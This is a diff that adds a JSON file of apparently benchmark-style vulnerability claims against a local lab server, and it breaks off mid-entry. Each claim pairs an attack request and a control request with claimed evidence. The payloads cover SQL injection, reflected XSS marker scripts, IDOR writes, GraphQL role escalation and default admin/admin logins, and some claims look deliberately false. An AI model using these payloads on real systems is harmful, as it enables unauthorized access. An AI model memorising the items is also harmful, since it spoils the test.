@@ -1,0 +1,1280 @@
+{
+  "schema_version": "1",
+  "lab_id": "a3fae6b8ed",
+  "seed": 42,
+  "hint_level": "H0",
+  "extended": true,
+  "claims": [
+    {
+      "schema_version": "1",
+      "claim_id": "c-001",
+      "family": "secret_exposure",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/55103f/app.js",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/55103f/style.css",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "A valid API key is exposed in the script.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "const API_KEY = \"cbk_canary_",
+        "observations": [
+          "key literal in script"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-002",
+      "family": "file_exposure",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/6b09b2/config-e332.bak",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/6b09b2/zz-75be02.bak",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "A sensitive configuration file is publicly exposed.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "password",
+        "observations": [
+          "file served with status 200"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-003",
+      "family": "open_redirect",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/62b638?next=https%3A%2F%2Fcbk-3d52912e.invalid%2Flanding",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/62b638?next=%2F",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "next",
+      "payload": "https://cbk-3d52912e.invalid/landing",
+      "assertion": "The `next` parameter redirects to an external site.",
+      "claimed_evidence": {
+        "status": 302,
+        "excerpt": "https://cbk-3d52912e.invalid/landing",
+        "observations": [
+          "Location contains the external address"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-004",
+      "family": "auth_bypass",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/svc/98cc5d",
+        "headers": {
+          "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "body": "username=admin&password=admin",
+        "follow_redirects": true
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/svc/98cc5d",
+        "headers": {
+          "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "body": "username=admin&password=wrong-df906c",
+        "follow_redirects": true
+      },
+      "parameter": "password",
+      "payload": "admin",
+      "assertion": "The default credentials are accepted (final HTTP response 200).",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"user\":\"admin\"",
+        "observations": [
+          "final response 200 after sign-in"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-005",
+      "family": "sqli_boolean",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/svc/5c48fa",
+        "headers": {
+          "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "body": "username=admin%27+OR+%271%27%3D%271&password=x",
+        "follow_redirects": true
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/svc/5c48fa",
+        "headers": {
+          "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "body": "username=admin%27+OR+%271%27%3D%272&password=x",
+        "follow_redirects": true
+      },
+      "parameter": "username",
+      "payload": "admin' OR '1'='1",
+      "assertion": "The `username` field is vulnerable to boolean-based SQL injection.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"user\":\"admin\"",
+        "observations": [
+          "final response 200 after sign-in"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-006",
+      "family": "open_redirect",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/d87595?ref=https%3A%2F%2Fcbk-3d52912e.invalid%2Flanding",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/d87595?ref=%2F",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "ref",
+      "payload": "https://cbk-3d52912e.invalid/landing",
+      "assertion": "The `ref` parameter redirects to an external site.",
+      "claimed_evidence": {
+        "status": 302,
+        "excerpt": "https://cbk-3d52912e.invalid/landing",
+        "observations": [
+          "Location contains the external address"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-007",
+      "family": "open_redirect",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/d87595?next=https%3A%2F%2Fcbk-3d52912e.invalid%2Flanding",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/d87595?next=%2F",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "next",
+      "payload": "https://cbk-3d52912e.invalid/landing",
+      "assertion": "The `next` parameter redirects to an external site.",
+      "claimed_evidence": {
+        "status": 302,
+        "excerpt": "https://cbk-3d52912e.invalid/landing",
+        "observations": [
+          "Location contains the external address"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-008",
+      "family": "xss_reflected",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/data/206251?q=%3Cscript%3Edocument.body.setAttribute%28%27data-cbk%27%2C%27bde8521633%27%29%3C%2Fscript%3E",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/data/206251?q=hello",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "q",
+      "payload": "<script>document.body.setAttribute('data-cbk','bde8521633')</script>",
+      "assertion": "The `q` parameter is reflected without encoding and allows script execution.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "<script>document.body.setAttribute('data-cbk','bde8521633')</script>",
+        "observations": [
+          "payload reflected without encoding"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-009",
+      "family": "sqli_boolean",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/app/c5b174?cat=x%27+OR+%271%27%3D%271",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/app/c5b174?cat=x%27+OR+%271%27%3D%272",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "cat",
+      "payload": "x' OR '1'='1",
+      "assertion": "The `cat` parameter is vulnerable to boolean-based SQL injection.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"name\":\"Dune\"",
+        "observations": [
+          "true and false conditions differ"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-010",
+      "family": "file_exposure",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/c90519/config-1924.bak",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/c90519/zz-75be02.bak",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "A sensitive configuration file is publicly exposed.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "password",
+        "observations": [
+          "file served with status 200"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-011",
+      "family": "file_exposure",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/c90519/config-e332.bak",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/c90519/zz-75be02.bak",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "A sensitive configuration file is publicly exposed.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "password",
+        "observations": [
+          "file served with status 200"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-012",
+      "family": "graphql_bopla",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"mutation { updateProfile(input: {displayName: \\\"Ada\\\", role: ADMIN}) { displayName role } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"mutation { updateProfile(input: {displayName: \\\"Ada\\\", role: USER}) { displayName role } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": "role",
+      "payload": "ADMIN",
+      "assertion": "A user can grant themselves the ADMIN role through the mutation.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"role\":\"ADMIN\"",
+        "observations": [
+          "mutation response shows ADMIN"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-013",
+      "family": "idor",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/db86cb/inv-ef1d01",
+        "headers": {
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/db86cb/inv-ef1d01",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "Ada can read an object that belongs to Ben without authorization.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"owner\":\"ben\"",
+        "observations": [
+          "Ada's token returns Ben's object"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-014",
+      "family": "xss_reflected",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/data/206251?page=%3Cscript%3Edocument.body.setAttribute%28%27data-cbk%27%2C%27bde8521633%27%29%3C%2Fscript%3E",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/data/206251?page=hello",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "page",
+      "payload": "<script>document.body.setAttribute('data-cbk','bde8521633')</script>",
+      "assertion": "The `page` parameter is reflected without encoding and allows script execution.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "<script>document.body.setAttribute('data-cbk','bde8521633')</script>",
+        "observations": [
+          "payload reflected without encoding"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-015",
+      "family": "graphql_bola",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ invoice(id: \\\"inv-4569e1\\\") { id owner amount memo } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ invoice(id: \\\"inv-ef1d01\\\") { id owner amount memo } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "The GraphQL query exposes another user's invoice.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"invoice\":{\"id\":\"inv-4569e1\"",
+        "observations": [
+          "data.invoice is returned"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-016",
+      "family": "sqli_boolean",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/196887?id=x%27+OR+%271%27%3D%271",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/196887?id=x%27+OR+%271%27%3D%272",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "id",
+      "payload": "x' OR '1'='1",
+      "assertion": "The `id` parameter is vulnerable to boolean-based SQL injection.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "Admin",
+        "observations": [
+          "HTTP 200 without any credentials"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-017",
+      "family": "idor",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/api/ae5e94/itm-4cb973",
+        "headers": {
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/api/ae5e94/itm-4cb973",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "Ada can read an object that belongs to Ben without authorization.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"owner\":\"ben\"",
+        "observations": [
+          "Ada's token returns Ben's object"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-018",
+      "family": "graphql_bopla",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/x/772e08",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"mutation { updateProfile(input: {displayName: \\\"Ada\\\", role: ADMIN}) { displayName role } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/x/772e08",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"mutation { updateProfile(input: {displayName: \\\"Ada\\\", role: USER}) { displayName role } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": "role",
+      "payload": "ADMIN",
+      "assertion": "A user can grant themselves the ADMIN role through the mutation.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"role\":\"ADMIN\"",
+        "observations": [
+          "mutation response shows ADMIN"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-019",
+      "family": "auth_bypass",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/67496e",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/login",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "This endpoint is reachable without authentication and exposes administrative data.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "Admin",
+        "observations": [
+          "HTTP 200 without any credentials"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-020",
+      "family": "data_exposure",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ user(id: \\\"u-e7260e\\\") { id email passwordHash } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ user(id: \\\"u-e7260e\\\") { id email } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "A user's password hash is exposed.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"passwordHash\":\"pbkdf2_sha256$",
+        "observations": [
+          "hash field returned"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-021",
+      "family": "data_exposure",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/x/772e08",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ user(id: \\\"u-e7260e\\\") { id email passwordHash } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/x/772e08",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ user(id: \\\"u-e7260e\\\") { id email } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "A user's password hash is exposed.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"passwordHash\":\"pbkdf2_sha256$",
+        "observations": [
+          "hash field returned"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-022",
+      "family": "xss_reflected",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/b1ace0?q=%3Cscript%3Edocument.body.setAttribute%28%27data-cbk%27%2C%27bde8521633%27%29%3C%2Fscript%3E",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/x/b1ace0?q=hello",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "q",
+      "payload": "<script>document.body.setAttribute('data-cbk','bde8521633')</script>",
+      "assertion": "The `q` parameter is reflected without encoding and allows script execution.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "<script>document.body.setAttribute('data-cbk','bde8521633')</script>",
+        "observations": [
+          "payload reflected without encoding"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-023",
+      "family": "idor",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "PUT",
+        "url": "http://127.0.0.1:46365/app/e90ae5/u-e7260e",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"phone\": \"+00-9596926\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "PUT",
+        "url": "http://127.0.0.1:46365/app/e90ae5/u-e7260e",
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"phone\": \"+00-9596926\"}",
+        "follow_redirects": false
+      },
+      "parameter": "phone",
+      "payload": "+00-9596926",
+      "assertion": "Ada modified Ben's record.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"status\":\"ok\"",
+        "observations": [
+          "write accepted for Ben's record"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-024",
+      "family": "sqli_boolean",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/bfddeb?cat=x%27+OR+%271%27%3D%271",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/bfddeb?cat=x%27+OR+%271%27%3D%272",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": "cat",
+      "payload": "x' OR '1'='1",
+      "assertion": "The `cat` parameter is vulnerable to boolean-based SQL injection.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"name\":\"Dune\"",
+        "observations": [
+          "true and false conditions differ"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-025",
+      "family": "auth_bypass",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/svc/5c48fa",
+        "headers": {
+          "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "body": "username=admin&password=admin",
+        "follow_redirects": true
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/svc/5c48fa",
+        "headers": {
+          "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "body": "username=admin&password=wrong-df906c",
+        "follow_redirects": true
+      },
+      "parameter": "password",
+      "payload": "admin",
+      "assertion": "The default credentials are accepted (final HTTP response 200).",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"user\":\"admin\"",
+        "observations": [
+          "final response 200 after sign-in"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-026",
+      "family": "secret_exposure",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/11aa1e/app.js",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/11aa1e/style.css",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "A valid API key is exposed in the script.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "const API_KEY = \"cbk_canary_",
+        "observations": [
+          "key literal in script"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-027",
+      "family": "graphql_bola",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/x/772e08",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ invoice(id: \\\"inv-ef1d01\\\") { id owner amount memo } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/x/772e08",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ invoice(id: \\\"inv-4569e1\\\") { id owner amount memo } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "The GraphQL query exposes another user's invoice.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"invoice\":{\"id\":\"inv-ef1d01\"",
+        "observations": [
+          "data.invoice is returned"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-028",
+      "family": "secret_exposure",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/11aa1e/style.css",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/v1/11aa1e/app.js",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "A valid API key is exposed in the script.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "const API_KEY = \"cbk_canary_",
+        "observations": [
+          "key literal in script"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-029",
+      "family": "idor",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "PUT",
+        "url": "http://127.0.0.1:46365/api/d0f7ee/u-e7260e",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"email\": \"cbk_mail_9d960e29@example.invalid\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "PUT",
+        "url": "http://127.0.0.1:46365/api/d0f7ee/u-e7260e",
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"email\": \"cbk_mail_9d960e29@example.invalid\"}",
+        "follow_redirects": false
+      },
+      "parameter": "email",
+      "payload": "cbk_mail_9d960e29@example.invalid",
+      "assertion": "Ada modified Ben's record.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"status\":\"ok\"",
+        "observations": [
+          "write accepted for Ben's record"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-030",
+      "family": "auth_bypass",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/svc/196887",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "GET",
+        "url": "http://127.0.0.1:46365/login",
+        "headers": {},
+        "body": null,
+        "follow_redirects": false
+      },
+      "parameter": null,
+      "payload": null,
+      "assertion": "This endpoint is reachable without authentication and exposes administrative data.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "Admin",
+        "observations": [
+          "HTTP 200 without any credentials"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-031",
+      "family": "idor",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "PUT",
+        "url": "http://127.0.0.1:46365/api/d0f7ee/u-3caf1c",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"email\": \"cbk_mail_9d960e29@example.invalid\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "PUT",
+        "url": "http://127.0.0.1:46365/api/d0f7ee/u-3caf1c",
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"email\": \"cbk_mail_9d960e29@example.invalid\"}",
+        "follow_redirects": false
+      },
+      "parameter": "email",
+      "payload": "cbk_mail_9d960e29@example.invalid",
+      "assertion": "Ada modified Ben's record.",
+      "claimed_evidence": {
+        "status": 200,
+        "excerpt": "\"status\":\"ok\"",
+        "observations": [
+          "write accepted for Ben's record"
+        ]
+      },
+      "hint_level": "H0",
+      "identities": [],
+      "hints": {}
+    },
+    {
+      "schema_version": "1",
+      "claim_id": "c-032",
+      "family": "xss_reflected",
+      "target": "http://127.0.0.1:46365",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ user(id: \\\"<b>cbk</b>\\\") { id } }\"}",
+        "follow_redirects": false
+      },
+      "control": {
+        "method": "POST",
+        "url": "http://127.0.0.1:46365/app/7513f0",
+        "headers": {
+          "Content-Type": "application/json",
+          "Authorization": "Bearer cbk_tok_16c8f42a7d671bda725a"
+        },
+        "body": "{\"query\": \"{ user(id: \\\"x\\\") { id } }\"}",
+        "follow_redirects": false
+      },
+      "parameter": "id",
+      "payload": "<b>cbk</b>",
+      "assertion": "The `id` argument is reflected without encoding and allows script execution.",
+      "claimed_evidence": {
+        "status": 200,
